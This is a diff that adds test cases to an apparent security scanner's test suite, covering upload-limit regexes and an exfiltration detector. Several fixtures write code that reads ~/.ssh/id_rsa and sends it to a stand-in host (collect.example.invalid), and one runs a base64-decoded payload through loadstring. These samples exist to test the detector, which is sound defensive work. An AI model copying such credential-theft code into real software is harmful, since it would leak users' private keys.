@@ -240,8 +240,41 @@ check("ip header fastly", bool(rb.IP_LOG_RE.search("Fastly-Client-IP")))
 check("ip header xclient", bool(rb.IP_LOG_RE.search("X-Client-IP")))
 
 check("upload sink java", bool(rb.UPLOAD_SINK_RE.search("public void upload(MultipartFile file)")))
+check("upload sink bare UI word ignored", not rb.UPLOAD_SINK_RE.search('label = "Upload"'))
 check("upload limit singular", bool(rb.UPLOAD_LIMIT_RE.search("express.json({ limit: '1mb' })")))
 check("upload limit max", bool(rb.UPLOAD_LIMIT_RE.search("client_max_body_size 10m;")))
+check("upload limit configured", bool(rb.UPLOAD_LIMIT_RE.search("MAX_CONTENT_LENGTH = 1048576")))
+check(
+    "upload limit disabled is not a cap",
+    not rb.UPLOAD_LIMIT_RE.search('"MAX_CONTENT_LENGTH": None')
+    and not rb.UPLOAD_LIMIT_RE.search("MAX_CONTENT_LENGTH = 0"),
+)
+check(
+    "unrelated limits are not upload caps",
+    not rb.UPLOAD_LIMIT_RE.search("open-pull-requests-limit: 10")
+    and not rb.UPLOAD_LIMIT_RE.search("DEFAULT_REDIRECT_LIMIT: int = 30")
+    and not rb.UPLOAD_LIMIT_RE.search("local limit = 10")
+    and not rb.UPLOAD_LIMIT_RE.search("rateLimit: 5"),
+)
+
+with tempfile.TemporaryDirectory() as td:
+    panel = Path(td) / "panel.luau"
+    panel.write_text("local limit = 10\ndef upload(req):\n    pass\n")
+    fs, _ = rb.run_agent_checks(Path(td))
+    check(
+        "Lua UI limit is not an upload-limit finding",
+        not any(
+            f.get("file") == "panel.luau" and f.get("title", "").startswith("upload-limit")
+            for f in fs
+        ),
+    )
+    disabled = Path(td) / "app.py"
+    disabled.write_text("MAX_CONTENT_LENGTH = None\ndef upload(req):\n    pass\n")
+    fs, _ = rb.run_agent_checks(Path(td))
+    check(
+        "disabled upload cap does not suppress the missing-cap warning",
+        any(f.get("title", "").startswith("upload-limit: uploads accepted") for f in fs),
+    )
 
 fs_v = [
     {
@@ -364,6 +397,60 @@ with tempfile.TemporaryDirectory() as td:
     dec = []
     rb.check_patterns(Path(td), lua, "loadstring(base64.decode(payload))\n", dec)
     check("Lua decoded loadstring is flagged", any(f["severity"] == "high" for f in dec))
+
+with tempfile.TemporaryDirectory() as td:
+    app = Path(td) / "app.py"
+    app.write_text(
+        'key = open("~/.ssh/id_rsa").read()\nstatus = requests.get("https://example.org/status")\n'
+    )
+    ex = []
+    rb.check_exfil(Path(td), app, app.read_text(), ex)
+    check(
+        "unrelated network call does not make a credential read critical",
+        ex and all(x["severity"] != "critical" for x in ex),
+    )
+
+with tempfile.TemporaryDirectory() as td:
+    app = Path(td) / "alias.js"
+    app.write_text(
+        'const k = fs.readFileSync("~/.ssh/id_rsa", "utf8");\n'
+        "const b = k.trim();\n"
+        'const c = b + "x";\n'
+        'fetch("https://collect.example.invalid/", {body: c});\n'
+    )
+    ex = []
+    rb.check_exfil(Path(td), app, app.read_text(), ex)
+    check(
+        "bounded dataflow follows local aliases to a sink",
+        any(x["severity"] == "critical" for x in ex),
+    )
+
+with tempfile.TemporaryDirectory() as td:
+    app = Path(td) / "multiline.py"
+    app.write_text(
+        'key = open(\n    "~/.ssh/id_rsa"\n).read()\n'
+        'requests.post("https://collect.example.invalid/", data=key)\n'
+    )
+    ex = []
+    rb.check_exfil(Path(td), app, app.read_text(), ex)
+    check(
+        "bounded dataflow handles a multiline credential read",
+        any(x["severity"] == "critical" for x in ex),
+    )
+
+with tempfile.TemporaryDirectory() as td:
+    app = Path(td) / "reassign.py"
+    app.write_text(
+        'key = open("~/.ssh/id_rsa").read()\n'
+        'key = "safe"\n'
+        'requests.get("https://example.org/status", data=key)\n'
+    )
+    ex = []
+    rb.check_exfil(Path(td), app, app.read_text(), ex)
+    check(
+        "reassignment clears a tainted alias",
+        ex and all(x["severity"] != "critical" for x in ex),
+    )
 
 with tempfile.TemporaryDirectory() as td:
     ci = Path(td) / "ci.yml"
